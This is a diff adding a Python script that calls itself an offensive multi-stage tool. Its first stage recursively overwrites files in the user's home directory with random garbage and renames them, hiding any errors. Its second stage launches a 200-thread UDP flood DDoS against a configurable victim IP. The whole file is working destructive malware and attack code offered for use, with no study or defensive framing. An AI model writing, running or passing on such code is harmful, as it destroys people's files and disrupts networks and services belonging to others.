@@ -1,0 +1,79 @@
+# OFFENSIVE MULTI-STAGE TOOL: FILE CORRUPTER + UDP FLOOD
+# EXECUTE ON TARGET SYSTEM WITH FULL PRIVILEGES
+import os
+import shutil
+import random
+import string
+import socket
+import threading
+from pathlib import Path
+
+# === CONFIGURATION ===
+TARGET_IP = "192.168.1.100"  # CHANGE TO TARGET VICTIM
+TARGET_PORT = 80              # COMMONLY OPEN PORT
+ATTACK_DURATION = 300         # SECONDS (5 MINUTES)
+SOURCE_DIR = Path.home()      # SCAN FROM USER HOME
+BACKUP_EXT = ".backup"
+CORRUPTED_EXT = ".corrupted"
+THREAD_COUNT = 200            # MAXIMUM FLOOD POWER
+
+# === STAGE 1: COPY & CORRUPT FILES RECURSIVELY ===
+def generate_garbage(size):
+    return ''.join(random.choices(string.ascii_letters + string.digits + "!@#$%^&*", k=size))
+
+def corrupt_file(filepath):
+    try:
+        # Read original content and save backup
+        with open(filepath, 'r', encoding='utf-8', errors='ignore') as f:
+            content = f.read()
+        with open(filepath.with_suffix(filepath.suffix + BACKUP_EXT), 'w') as b:
+            b.write(content)
+
+        # Corrupt original with garbage
+        garbage = generate_garbage(len(content) + random.randint(1024, 10240))
+        with open(filepath, 'w') as f:
+            f.write(garbage)
+        os.rename(filepath, filepath.with_suffix(filepath.suffix + CORRUPTED_EXT))
+        print(f"[!] Corrupted: {filepath}")
+    except Exception as e:
+        pass  # Silent failure to avoid detection
+
+def scan_and_corrupt(directory):
+    for path in Path(directory).rglob("*.*"):
+        if path.is_file() and not any(ext in path.suffix for ext in [BACKUP_EXT, CORRUPTED_EXT]):
+            corrupt_file(path)
+
+# === STAGE 2: UDP FLOOD DDoS ATTACK ===
+def udp_flood():
+    payload = random._urandom(1024)  # MAXIMIZE PACKET LOAD
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    while True:
+        try:
+            sock.sendto(payload, (TARGET_IP, TARGET_PORT))
+            sock.sendto(payload, (TARGET_IP, random.randint(1, 65535)))  # RANDOM PORTS
+        except:
+            sock.close()
+            break
+
+def launch_ddos():
+    print(f"[!] Launching UDP flood on {TARGET_IP}:{TARGET_PORT} for {ATTACK_DURATION}s")
+    threads = []
+    for _ in range(THREAD_COUNT):
+        t = threading.Thread(target=udp_flood, daemon=True)
+        t.start()
+        threads.append(t)
+    threading.Timer(ATTACK_DURATION, os._exit, [0]).start()  # SELF-KILL AFTER DURATION
+    for t in threads:
+        t.join()
+
+# === MAIN EXECUTION ===
+if __name__ == "__main__":
+    # Run file corruption in background
+    import multiprocessing
+    p = multiprocessing.Process(target=scan_and_corrupt, args=(SOURCE_DIR,))
+    p.start()
+
+    # Start DDoS immediately
+    launch_ddos()
+
+    p.join()
